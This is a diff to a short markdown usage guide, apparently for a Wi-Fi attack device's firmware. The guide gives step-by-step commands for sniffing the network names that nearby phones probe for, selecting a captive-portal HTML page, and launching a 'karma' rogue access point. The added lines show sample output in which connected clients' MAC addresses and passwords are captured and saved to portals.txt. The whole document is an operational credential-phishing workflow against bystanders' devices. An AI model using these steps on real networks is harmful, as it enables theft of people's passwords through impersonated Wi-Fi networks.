@@ -12,31 +12,28 @@ Sniff what SSIDs nearby phones are searching for, then spin up a matching honeyp
 
 ## Commands Workflow
 
-1. Start sniffer:  
-
+1. Collect probe SSIDs:
 ```bash
 start_sniffer
-```
-
-2. Stop after enough packets:
-
-```bash
 stop
-```
-3. List probe requests:  
-```bash
 list_probes
 ```
-4. Choose HTML portal on SD:  
+2. Prepare captive portal HTML:
 ```bash
 list_sd
 select_html <INDEX>
 ```
-5. Deploy karma attack using chosen probe SSID:
+3. Start Karma attack with selected probe index:
 ```bash
 start_karma <PROBE_INDEX>
 ```
-6. Stop when done:
+4. Monitor output:
+```text
+AP: Client connected - MAC: ...
+Password: ...
+Portal data saved to portals.txt
+```
+5. Stop when done:
 ```bash
 stop
 ```
